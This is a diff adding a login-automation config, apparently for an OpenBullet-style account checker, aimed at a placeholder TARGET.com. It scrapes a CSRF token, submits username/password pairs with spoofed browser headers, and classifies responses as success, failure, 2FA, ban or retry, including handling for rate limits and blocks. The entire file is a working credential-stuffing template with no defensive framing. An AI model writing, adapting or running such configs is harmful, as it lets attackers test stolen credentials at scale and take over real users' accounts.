@@ -1,0 +1,76 @@
+# ============================================
+# CSRF Protected Login Template
+# ============================================
+# Target: Sites with CSRF token protection
+# Type: Two-step flow (GET token, POST login)
+# ============================================
+
+# Step 1: Get the login page to retrieve CSRF token and cookies
+REQUEST GET "https://TARGET.com/login"
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+  HEADER "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8"
+  HEADER "Accept-Language: en-US,en;q=0.5"
+  HEADER "Accept-Encoding: gzip, deflate, br"
+  HEADER "Connection: keep-alive"
+  HEADER "Upgrade-Insecure-Requests: 1"
+
+# Step 2: Parse CSRF token (try multiple common patterns)
+# Pattern 1: Hidden input field
+PARSE "<SOURCE>" LR "name=\"_token\" value=\"" "\"" -> VAR "CSRF"
+
+# Pattern 2: If Pattern 1 fails, try meta tag
+IF "<CSRF>" EqualTo ""
+  PARSE "<SOURCE>" LR "name=\"csrf-token\" content=\"" "\"" -> VAR "CSRF"
+ENDIF
+
+# Pattern 3: If still empty, try another common format
+IF "<CSRF>" EqualTo ""
+  PARSE "<SOURCE>" LR "csrf_token\":\"" "\"" -> VAR "CSRF"
+ENDIF
+
+# Pattern 4: X-CSRF-Token in script
+IF "<CSRF>" EqualTo ""
+  PARSE "<SOURCE>" LR "\"csrfToken\":\"" "\"" -> VAR "CSRF"
+ENDIF
+
+# Step 3: Submit login with CSRF token
+REQUEST POST "https://TARGET.com/login"
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+  HEADER "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8"
+  HEADER "Accept-Language: en-US,en;q=0.5"
+  HEADER "Accept-Encoding: gzip, deflate, br"
+  HEADER "Content-Type: application/x-www-form-urlencoded"
+  HEADER "Origin: https://TARGET.com"
+  HEADER "Referer: https://TARGET.com/login"
+  HEADER "Connection: keep-alive"
+  CONTENT "email=<USER>&password=<PASS>&_token=<CSRF>"
+
+# Alternative: If site expects CSRF in header instead
+# REQUEST POST "https://TARGET.com/login"
+#   HEADER "X-CSRF-TOKEN: <CSRF>"
+#   HEADER "Content-Type: application/json"
+#   CONTENT "{\"email\":\"<USER>\",\"password\":\"<PASS>\"}"
+
+# Step 4: Determine result
+KEYCHECK
+  KEYCHAIN SUCCESS OR
+    KEY "<SOURCE>" Contains "Welcome"
+    KEY "<SOURCE>" Contains "Dashboard"
+    KEY "<SOURCE>" Contains "Logout"
+    KEY "<ADDRESS>" Contains "/dashboard"
+    KEY "<ADDRESS>" Contains "/home"
+  KEYCHAIN FAILURE OR
+    KEY "<SOURCE>" Contains "Invalid"
+    KEY "<SOURCE>" Contains "incorrect"
+    KEY "<SOURCE>" Contains "CSRF token mismatch"
+    KEY "<SOURCE>" Contains "token expired"
+  KEYCHAIN CUSTOM "2FA" OR
+    KEY "<SOURCE>" Contains "verification"
+    KEY "<SOURCE>" Contains "two-factor"
+  KEYCHAIN BAN OR
+    KEY "<RESPONSECODE>" EqualTo "403"
+    KEY "<SOURCE>" Contains "blocked"
+  KEYCHAIN RETRY OR
+    KEY "<RESPONSECODE>" EqualTo "419"
+    KEY "<RESPONSECODE>" EqualTo "429"
+    KEY "<RESPONSECODE>" EqualTo "503"
